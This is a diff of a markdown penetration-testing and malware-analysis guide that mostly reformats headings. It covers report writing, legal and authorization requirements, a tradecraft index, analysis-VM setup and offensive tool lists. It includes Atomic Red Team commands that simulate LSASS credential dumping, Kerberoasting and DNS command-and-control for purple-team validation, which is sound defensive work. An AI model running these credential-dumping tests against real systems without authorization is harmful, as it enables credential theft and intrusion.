@@ -1278,7 +1255,8 @@ A prior approval does not automatically authorize new targets, new methods, or r
 
 The phase-to-procedure mapping is in [Engagement Phases at a Glance](PlayBooks/NetworkAuditPlayBook.md#engagement-phases-at-a-glance). Its planning-to-reporting structure follows [NIST SP 800-115](https://csrc.nist.gov/pubs/sp/800/115/final).
 
-### Reporting and Severity
+<a id="reporting-and-severity"></a>
+#### Reporting & Severity
 
 Recommended report section order:
 
@@ -1309,13 +1287,13 @@ Severity is a scored rating, not a measure of how easy a flaw is to exploit. For
 
 ---
 
-## Report Writing
+### Report Writing
 
 The template below is a minimal counts-only outline. The maintained versions in [Templates/](Templates/README.md) add document control, scope, methodology, CVSS v4.0 vectors, remediation tracking, retest records and filled examples; CI checks their structure and CVSS vector grammar, not their content.
 
 **Canonical reference:** [Executive Summary Template](Templates/executive-summary.md) — this section is a summary.
 
-### Executive Summary Template
+#### Executive Summary Template
 ```markdown
 # Executive Summary
 
@@ -1342,15 +1320,15 @@ Overall Risk: [Critical/High/Medium/Low]
 
 ---
 
-## Legal & Ethical Considerations
+### Legal & Ethical Considerations
 
-### Legal Framework
+#### Legal Framework
 - **CFAA (United States):** 18 U.S.C. § 1030 defines specific computer-related offenses; whether conduct meets a provision depends on its elements and the facts. [Read the current statute](https://uscode.house.gov/us/usc/t18/s1030/).
 - **GDPR (EU):** Where it applies, the General Data Protection Regulation governs processing of personal data and sets duties for controllers and processors. [Read Regulation (EU) 2016/679](https://eur-lex.europa.eu/eli/reg/2016/679/oj/eng).
 - **Authorization:** Obtain written authorization and document scope before a professional assessment. Treat this as a required engagement safeguard; specific legal requirements depend on the activity and jurisdiction.
 - **Scope and reporting:** Stay within the approved scope, protect collected data, and report findings through the agreed disclosure process.
 
-### Responsible Disclosure
+#### Responsible Disclosure
 1. Discover vulnerability
 2. Verify the issue
 3. Document thoroughly
@@ -1360,20 +1338,19 @@ Overall Risk: [Critical/High/Medium/Low]
 
 [Return to Table of Contents](#master-table-of-contents)
 
----
+<a id="part-xi-tradecraft-reference"></a>
+## 📚 Part XI: Tradecraft Reference
 
-# PART XI: TRADECRAFT REFERENCE
- 
 <a id="overview"></a>
-## 🧭 Overview
- 
+### 🧭 Overview
+
 Operational tradecraft reference covering C2 frameworks, evasion techniques, living-off-the-land,
 OSINT methodology, network detection, and Active Directory - structured for both red team and blue
 team practitioners. Each file covers offensive technique context alongside detection, hunting, and
 defensive hardening guidance.
- 
-### Contents
- 
+
+#### Contents
+
 | File | Coverage | MITRE ATT&CK |
 |---|---|---|
 | [C2 Frameworks](Tradecraft/c2-frameworks.md) | Cobalt Strike, Sliver, Havoc, malleable C2, redirectors, JA3 detection | TA0011 |
@@ -1382,9 +1359,9 @@ defensive hardening guidance.
 | [OSINT & Threat Intel](Tradecraft/osint-threat-intel.md) | Maltego, SpiderFoot, Shodan, amass, trufflehog, MISP, OpenCTI, IOC lifecycle | TA0043 |
 | [Network Detection](Tradecraft/network-detection.md) | Zeek, Suricata, Wireshark, pktmon, Defender for Endpoint KQL, beacon detection, DNS tunneling | TA0010, TA0011 |
 | [Active Directory](Tradecraft/active-directory.md) | BloodHound, Kerberoasting, Golden/Silver/Diamond tickets, DCSync, domain persistence, hardening | TA0006, TA0004, TA0008, TA0003 |
- 
-### Analysis Environment Quick Reference
- 
+
+#### Analysis Environment Quick Reference
+
 **Windows (FLARE VM)**
 
 > FLARE VM's upstream installer currently requires an Unrestricted execution policy. Apply its documented setup only in a fresh, disposable analysis VM; record and restore the pre-install policy during cleanup. Do not weaken policy on a personal or production workstation. See the [official FLARE VM setup guide](https://github.com/mandiant/flare-vm#installation).
@@ -1402,7 +1379,7 @@ defensive hardening guidance.
 #   (successor to Process Hacker), Regshot, FakeNet-NG, CyberChef, dnSpyEx,
 #   de4dot-cex, Wireshark. The package list changes; check config.xml upstream.
 ```
- 
+
 **Linux (REMnux)**
 ```bash
 # Install REMnux on Ubuntu (see docs.remnux.org for the current SHA256 to verify)
@@ -1412,7 +1389,7 @@ sudo remnux install
 # Installs: Volatility 3, YARA, Ghidra, radare2/Cutter, oledump, pdf-parser,
 #           NetworkMiner, Wireshark, FakeNet-NG, inetsim
 ```
- 
+
 **Memory Forensics (Volatility 3)**
 ```bash
 pip3 install volatility3   # on Kali/Debian, install inside a venv or with pipx (externally managed Python)
@@ -1423,7 +1400,7 @@ vol -f memory.dmp windows.malware.malfind   # injected code (older releases: win
 vol -f memory.dmp windows.netscan       # network connections
 vol -f memory.dmp windows.malware.hollowprocesses   # older releases: windows.hollowprocesses
 ```
- 
+
 **Key Detection Tools**
 ```
 PE-sieve    - scan running processes for injection/hollowing (Windows)
@@ -1435,8 +1412,8 @@ Sysmon      - extended Windows event telemetry
 Sigma       - cross-platform detection rule format
 CyberChef   - decode obfuscated payloads (browser / cross-platform)
 ```
- 
-### Purple Team Validation
+
+#### Purple Team Validation
 ```powershell
 # Install Atomic Red Team
 Install-Module -Name invoke-atomicredteam,powershell-yaml -Scope CurrentUser
@@ -1449,35 +1426,34 @@ Invoke-AtomicTest T1003.001   # LSASS dump           → active-directory.md
 Invoke-AtomicTest T1558.003   # Kerberoasting        → active-directory.md
 Invoke-AtomicTest T1071.004   # DNS C2               → network-detection.md
 ```
- 
+
 [Return to Table of Contents](#master-table-of-contents)
 
----
+<a id="appendices"></a>
+## 📌 Appendices
 
-# APPENDICES
+### Essential Tools Reference
 
-## Essential Tools Reference
-
-### Reconnaissance Tools
+#### Reconnaissance Tools
 - nmap - Network scanner
 - masscan - Fast port scanner
 - theHarvester - OSINT gathering
 - Shodan - Internet device search
 - Maltego - OSINT visualization
 
-### Exploitation Tools
+#### Exploitation Tools
 - Metasploit - Exploitation framework
 - sqlmap - SQL injection
 - BeEF - Browser exploitation
 - Responder - Credential capture
 
-### Post-Exploitation Tools
+#### Post-Exploitation Tools
 - Mimikatz - Credential dumping
 - BloodHound - AD analysis
 - PowerSploit - PowerShell toolkit (archived upstream; no longer maintained)
 - Empire - Post-exploitation framework (maintained by BC Security; the original project is archived)
 
-## Common Ports Reference
+### Common Ports Reference
 ```
 21    - FTP
 22    - SSH
@@ -1501,6 +1477,7 @@ Invoke-AtomicTest T1071.004   # DNS C2               → network-detection.md
 
 <a id="related-files"></a>
 ## 📎 See Also
+
 - [README.md](README.md) - Repo index
 - [START_HERE.md](START_HERE.md) - Navigation guide for all sections
 - [ENHANCED_MASTER_GUIDE.md](ENHANCED_MASTER_GUIDE.md) - Enhanced version with PNWC operational experience
